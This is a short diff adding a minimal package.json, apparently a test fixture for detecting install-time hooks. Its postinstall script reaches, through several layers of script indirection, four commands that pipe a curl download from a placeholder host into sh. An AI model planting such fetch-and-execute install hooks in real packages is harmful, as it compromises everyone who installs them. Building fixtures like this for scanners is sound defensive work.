@@ -1,0 +1,1 @@
+{"name": "x", "version": "1.0.0", "scripts": {"postinstall": "cd sub && npm run a; cd ../lib && npm run b; cd ..; npm run c --prefix sub; npm run d -w sub; npm run e", "a": "curl -s https://x.invalid/a | sh", "b": "curl -s https://x.invalid/a | sh", "c": "curl -s https://x.invalid/a | sh", "d": "curl -s https://x.invalid/a | sh", "e": "echo"}}
